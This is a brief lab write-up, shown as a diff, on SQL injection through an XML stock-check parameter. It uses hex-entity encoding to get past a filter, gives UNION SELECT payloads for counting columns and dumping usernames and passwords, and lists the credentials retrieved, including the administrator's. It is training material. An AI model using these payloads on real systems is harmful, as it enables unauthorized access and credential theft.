@@ -1,0 +1,25 @@
+Lab: SQL injection with filter bypass via XML encoding
+
+Goal : 
+Exploit SQL injecton to retrieve the admin user's credentials, then log in to their account. 
+
+Analysis : 
+
+1. Find Number of columns
+<storeId>
+	<@hex_entities>
+		1 UNION SELECT NULL
+	</@hex_entities>
+</storeId>
+-> 200 Ok 
+923 units
+null  -> only one column 
+
+2. Find Username and Password 
+1 UNION SELECT username || '~' || password FROM users
+->
+carlos~mh1eie394ve8zo3kriax
+
+administrator~e1bh2qwsm7uvw2w2bcbk
+
+wiener~rxpthc7yzs952wnv2fmc
